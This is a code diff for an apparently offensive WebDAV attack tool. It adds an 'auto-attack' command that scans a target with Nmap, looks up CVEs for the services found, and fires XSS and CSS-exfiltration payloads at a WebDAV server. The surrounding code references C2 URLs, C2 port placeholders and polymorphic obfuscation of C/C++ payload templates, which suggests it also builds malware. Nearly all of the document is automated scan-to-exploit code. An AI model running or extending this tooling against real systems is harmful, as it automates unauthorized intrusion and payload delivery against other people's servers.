@@ -11,6 +11,9 @@ from shutil import copyfile
 from webdav_security_tester import WebDAVSecurityTester
 from webdav_server import DAVServer
 from url_payload_generator import URLPayloadGenerator
+from nmap_scanner import NmapScanner
+from cve_lookup import CVELookup
+from payload_mapper import PayloadMapper
 
 # Setup basic logging for the CLI tool itself.
 logging.basicConfig(level=logging.INFO, format='%(asctime)s - [%(levelname)s] %(name)s (CLI): %(message)s')
@@ -55,6 +58,77 @@ def generate_attack_package(p_path, d_path, c2_url):
         logger.error(f"File not found during package generation: {e}. Please check your paths.")
     except Exception as e:
         logger.critical(f"An unexpected error occurred during package generation: {e}", exc_info=True)
+
+
+def auto_attack(args):
+    """
+    Orchestrates the auto-attack process.
+    """
+    logger.info(f"Starting auto-attack on target: {args.target}")
+
+    # 1. Scan the target
+    scanner = NmapScanner()
+    scan_results = scanner.scan(args.target)
+    if not scan_results:
+        logger.error("Nmap scan failed. Aborting auto-attack.")
+        return
+
+    # 2. Look up CVEs
+    cve_lookup = CVELookup()
+    all_cves = []
+    if 'scan' in scan_results:
+        for host in scan_results['scan']:
+            if 'tcp' in scan_results['scan'][host]:
+                for port in scan_results['scan'][host]['tcp']:
+                    service = scan_results['scan'][host]['tcp'][port]
+                    keyword = f"{service['product']} {service['version']}"
+                    logger.info(f"Searching for CVEs related to: {keyword}")
+                    cves = cve_lookup.search(keyword)
+                    if cves and 'vulnerabilities' in cves:
+                        all_cves.extend(cves['vulnerabilities'])
+
+    if not all_cves:
+        logger.warning("No CVEs found for the discovered services.")
+        return
+
+    # 3. Map CVEs to payloads and run tests
+    mapper = PayloadMapper()
+    config = {
+        'webdav_url': args.url,
+        'username': args.username,
+        'password': args.password,
+        'output_dir': args.output_dir,
+        'report_dir': args.report_dir or os.path.join(args.output_dir, 'reports'),
+        'timeout': args.timeout,
+        'verify_ssl': args.verify_ssl,
+        'log_level': getattr(logging, args.log_level.upper())
+    }
+    tester = WebDAVSecurityTester(config)
+
+    for cve in all_cves:
+        description = cve['cve']['descriptions'][0]['value']
+        payload_type = mapper.map(description)
+        if payload_type:
+            logger.info(f"Found matching payload type '{payload_type}' for CVE {cve['cve']['id']}")
+            # This is a simplified example. A real implementation would need to
+            # select a specific payload and parameters based on the CVE.
+            if payload_type == 'svg':
+                tester.run_test('svg', 'script_tag', params={'js_code': "alert('XSS');"})
+            elif payload_type == 'css':
+                tester.run_test('css', 'background_exfil', params={'callback_url': 'http://localhost:8000/callback'})
+            elif payload_type == 'url':
+                # The URL payload generator requires a C2 URL and decoy path, which are not
+                # available in this context. This highlights the need for more advanced
+                # payload parameter generation.
+                logger.warning("URL payload type not yet supported in auto-attack mode.")
+        else:
+            logger.warning(f"No matching payload generator for CVE {cve['cve']['id']}")
+
+    report_file_path = tester.generate_report()
+    if report_file_path:
+        logger.info(f"Auto-attack finished. Report generated at: {report_file_path}")
+    else:
+        logger.warning("Auto-attack finished, but report generation failed or no results to report.")
 
 
 def main():
@@ -129,6 +203,18 @@ def main():
     build_parser.add_argument('--var2', required=True, help='Value for placeholder ##V2## (e.g., C2 Port).')
     build_parser.add_argument('--polymorphic', action='store_true', help='Enable polymorphic obfuscation for C/C++ templates.')
 
+    # --- Auto-Attack Command ---
+    auto_attack_parser = subparsers.add_parser("auto-attack", help="Automatically scan a target, find vulnerabilities, and generate payloads.")
+    auto_attack_parser.add_argument('--target', required=True, help='The target IP address or hostname to scan.')
+    auto_attack_parser.add_argument('--url', required=True, help='Target WebDAV server URL.')
+    auto_attack_parser.add_argument('--username', help='Username for WebDAV authentication.')
+    auto_attack_parser.add_argument('--password', help='Password for WebDAV authentication.')
+    auto_attack_parser.add_argument('--timeout', type=int, default=30, help='Request timeout in seconds.')
+    auto_attack_parser.add_argument('--no-verify-ssl', action='store_false', dest='verify_ssl', default=True, help='Disable SSL certificate verification.')
+    auto_attack_parser.add_argument('--output-dir', default='./ewt_output', help="Main directory for tool output.")
+    auto_attack_parser.add_argument('--report-dir', help="Specific directory for Markdown reports.")
+    auto_attack_parser.add_argument('--log-level', default='INFO', choices=['DEBUG', 'INFO', 'WARNING', 'ERROR', 'CRITICAL'], help='Set console logging level.')
+
     args = parser.parse_args()
 
     if hasattr(args, 'log_level'):
@@ -163,6 +249,10 @@ def main():
         except Exception as e:
             logger.critical(f"An error occurred during payload generation: {e}", exc_info=True)
             sys.exit(1)
+        sys.exit(0)
+
+    if args.command == "auto-attack":
+        auto_attack(args)
         sys.exit(0)
 
     # --- Logic for 'test' and 'batch' ---
